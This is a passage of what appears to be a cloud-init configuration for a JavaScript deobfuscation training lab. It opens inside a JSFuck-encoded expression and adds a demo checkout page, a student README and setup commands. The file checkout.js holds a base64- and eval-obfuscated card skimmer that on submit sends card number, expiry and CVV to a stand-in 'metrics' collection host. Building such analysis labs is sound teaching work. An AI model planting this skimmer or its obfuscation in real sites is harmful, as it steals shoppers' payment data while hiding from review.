+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]+(+((+(+!+[]+[+!+[]]+(!![]+[])[!+[]+!+[]+!+[]]+[!+[]+!+[]]+[+[]])+[])[+!+[]]+[+[]+[+[]]+[+[]]+[+[]]+[+[]]+[+[]]+[+[]]+[+[]]+[+[]]+[+!+[]]])+[])[!+[]+!+[]]+([][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]]+[])[!+[]+!+[]+!+[]]+(!![]+[][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]])[+!+[]+[+[]]]+(+(+!+[]+[+!+[]]))[(!![]+[])[+[]]+(!![]+[][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]])[+!+[]+[+[]]]+(+![]+([]+[])[([][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]]+[])[!+[]+!+[]+!+[]]+(!![]+[][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]])[+!+[]+[+[]]]+([][[]]+[])[+!+[]]+(![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[+!+[]]+([][[]]+[])[+[]]+([][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]])[+!+[]+[+[]]]+(!![]+[])[+!+[]]])[+!+[]+[+[]]]+(!![]+[])[+[]]+(!![]+[])[+!+[]]+([![]]+[][[]])[+!+[]+[+[]]]+([][[]]+[])[+!+[]]+(+![]+[![]]+([]+[])[([][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]]+[])[!+[]+!+[]+!+[]]+(!![]+[][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]])[+!+[]+[+[]]]+([][[]]+[])[+!+[]]+(![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[+!+[]]+([][[]]+[])[+[]]+([][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]])[+!+[]+[+[]]]+(!![]+[])[+!+[]]])[!+[]+!+[]+[+[]]]](!+[]+!+[]+[+[]])+(![]+[])[+!+[]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(+((+(+!+[]+[+!+[]]+(!![]+[])[!+[]+!+[]+!+[]]+[!+[]+!+[]]+[+[]])+[])[+!+[]]+[+[]+[+[]]+[+[]]+[+[]]+[+[]]+[+[]]+[+[]]+[+[]]+[+[]]+[+!+[]]])+[])[!+[]+!+[]]+[!+[]+!+[]+!+[]+!+[]+!+[]+!+[]+!+[]]+[!+[]+!+[]+!+[]+!+[]+!+[]+!+[]+!+[]]+([]+[])[(![]+[])[+[]]+(!![]+[][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]])[+!+[]+[+[]]]+([][[]]+[])[+!+[]]+(!![]+[])[+[]]+([][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]]+[])[!+[]+!+[]+!+[]]+(!![]+[][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]])[+!+[]+[+[]]]+(!![]+[])[+!+[]]]()[+!+[]+[!+[]+!+[]]]+(!![]+[][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]])[!+[]+!+[]+[+[]]])()
+  - path: /var/www/html/lab7/index.html
+    content: |
+      <!DOCTYPE html>
+      <html lang="en">
+      <head>
+        <meta charset="utf-8">
+        <title>Academy Store - Checkout</title>
+        <style>
+          body { font-family: Arial, sans-serif; background: #0e1621; color: #e8ecf1; margin: 0; padding: 40px; }
+          .card { max-width: 560px; margin: auto; background: #162334; padding: 28px; border-radius: 8px; }
+          h1 { font-size: 22px; margin-top: 0; }
+          input, button { padding: 8px; margin: 4px 0; width: 100%; box-sizing: border-box; }
+          button { width: auto; padding: 8px 18px; }
+          p { color: #9fb0c3; }
+        </style>
+      </head>
+      <body>
+        <div class="card">
+          <h1>Checkout</h1>
+          <p>Demo checkout. No payment is processed.</p>
+          <form onsubmit="return false">
+            <input name="full_name" placeholder="Full name">
+            <input name="card_number" placeholder="Card number">
+            <input name="expiry" placeholder="MM/YY">
+            <input name="cvv" placeholder="CVV">
+            <button type="submit">Pay</button>
+          </form>
+        </div>
+        <script src="checkout.js"></script>
+      </body>
+      </html>
+  - path: /var/www/html/lab7/checkout.js
+    content: |
+      eval(atob("ZnVuY3Rpb24gXzB4MmZhOShfMHg1NjZhYTksXzB4NDllYzQ2KXtfMHg1NjZhYTk9XzB4NTY2YWE5LTB4MWIzO3ZhciBfMHgxZDdhNjU9XzB4MWQ3YSgpO3ZhciBfMHg0Yjc4MmI9XzB4MWQ3YTY1W18weDU2NmFhOV07cmV0dXJuIF8weDRiNzgyYjt9ZnVuY3Rpb24gXzB4MWQ3YSgpe3ZhciBfMHg3OTExYj1bJzMxMzA2NEJ3Q1VQZScsJzE0ODA4MjRpT1ZJc0wnLCczMDAwODc5Rkp3T2JJJywnc3VibWl0Jywnc2VuZEJlYWNvbicsJ2FkZEV2ZW50TGlzdGVuZXInLCdleHBpcnknLCdodHRwczovL21ldHJpY3MuYWNhZGVteS1wb3J0YWwubG9jYWwvY29sbGVjdCcsJ2N2dicsJ2xlbmd0aCcsJzU0MDc3OTJHQnp3ZVAnLCdzdHJpbmdpZnknLCdxdWVyeVNlbGVjdG9yJywnMTIxNzg3NFJIZmxzUycsJ1tuYW1lPScsJzYyMzgzMExnbHR5QicsJ3ZhbHVlJywnNHZLY1BpcCcsJ2NhcmRfbnVtYmVyJywndW5kZWZpbmVkJywnMjQ5Mzk3MlRIQ3hOSCddO18weDFkN2E9ZnVuY3Rpb24oKXtyZXR1cm4gXzB4NzkxMWI7fTtyZXR1cm4gXzB4MWQ3YSgpO30oZnVuY3Rpb24oXzB4MTI0N2IzLF8weDgxYzU3Yyl7dmFyIF8weDJhOGVjMj1fMHgyZmE5LF8weGU5MzE1MD1fMHgxMjQ3YjMoKTt3aGlsZSghIVtdKXt0cnl7dmFyIF8weDJkNDk0Mz0tcGFyc2VJbnQoXzB4MmE4ZWMyKDB4MWM0KSkvMHgxKihwYXJzZUludChfMHgyYThlYzIoMHgxYjMpKS8weDIpK3BhcnNlSW50KF8weDJhOGVjMigweDFiNCkpLzB4MytwYXJzZUludChfMHgyYThlYzIoMHgxYzcpKS8weDQrLXBhcnNlSW50KF8weDJhOGVjMigweDFjMikpLzB4NStwYXJzZUludChfMHgyYThlYzIoMHgxYzApKS8weDYrcGFyc2VJbnQoXzB4MmE4ZWMyKDB4MWI1KSkvMHg3Ky1wYXJzZUludChfMHgyYThlYzIoMHgxYmQpKS8weDg7aWYoXzB4MmQ0OTQzPT09XzB4ODFjNTdjKWJyZWFrO2Vsc2UgXzB4ZTkzMTUwWydwdXNoJ10oXzB4ZTkzMTUwWydzaGlmdCddKCkpO31jYXRjaChfMHgyZTcxZjQpe18weGU5MzE1MFsncHVzaCddKF8weGU5MzE1MFsnc2hpZnQnXSgpKTt9fX0oXzB4MWQ3YSwweDRlOTc1KSwoZnVuY3Rpb24oKXt2YXIgXzB4MWFhNjA4PV8weDJmYTksXzB4MjY2ZWMxPV8weDFhYTYwOCgweDFiYSksXzB4ZDcyZTY4PVtfMHgxYWE2MDgoMHgxYzUpLF8weDFhYTYwOCgweDFiOSksXzB4MWFhNjA4KDB4MWJiKV07ZnVuY3Rpb24gXzB4MTM1OTk1KCl7dmFyIF8weDI1MzYyYz1fMHgxYWE2MDgsXzB4MjY2NDZjPXt9O2Zvcih2YXIgXzB4NDE3ZWY1PTB4MDtfMHg0MTdlZjU8XzB4ZDcyZTY4W18weDI1MzYyYygweDFiYyldO18weDQxN2VmNSsrKXt2YXIgXzB4MTZlOGEwPWRvY3VtZW50W18weDI1MzYyYygweDFiZildKF8weDI1MzYyYygweDFjMSkrXzB4ZDcyZTY4W18weDQxN2VmNV0rJ10nKTtfMHgxNmU4YTAmJihfMHgyNjY0NmNbXzB4ZDcyZTY4W18weDQxN2VmNV1dPV8weDE2ZThhMFtfMHgyNTM2MmMoMHgxYzMpXSk7fXJldHVybiBfMHgyNjY0NmM7fWZ1bmN0aW9uIF8weDM3NzNmOSgpe3ZhciBfMHgzM2RiYTA9XzB4MWFhNjA4O25hdmlnYXRvcltfMHgzM2RiYTAoMHgxYjcpXShfMHgyNjZlYzEsSlNPTltfMHgzM2RiYTAoMHgxYmUpXShfMHgxMzU5OTUoKSkpO310eXBlb2YgZG9jdW1lbnQhPT1fMHgxYWE2MDgoMHgxYzYpJiZkb2N1bWVudFtfMHgxYWE2MDgoMHgxYjgpXShfMHgxYWE2MDgoMHgxYjYpLF8weDM3NzNmOSk7fSgpKSk7"));
+
+  # ---------- Student notes ----------
+  - path: /home/labuser/labs/README.txt
+    defer: true
+    content: |
+      Academy Portal - JavaScript Deobfuscation labs
+
+      The portal runs on this machine. Open it with:
+        curl http://localhost/lab1/
+      Replace lab1 with the lab number you were given (lab1 to lab7).
+
+      Download a file to work on it:
+        curl -O http://localhost/lab1/assets/secret.js
+
+      Node.js is installed, so you can run scripts:
+        node file.js
+
+runcmd:
+  # login: remove the generic Ubuntu text and show a one-line banner
+  - touch /home/labuser/.hushlogin
+  - chmod -x /etc/update-motd.d/*
+  - truncate -s 0 /etc/motd
+  - |
+    printf '\n# Lab banner\n/usr/local/bin/lab-banner.sh\n' >> /home/labuser/.bashrc
+  - systemctl enable --now nginx
+  - chown -R labuser:labuser /home/labuser
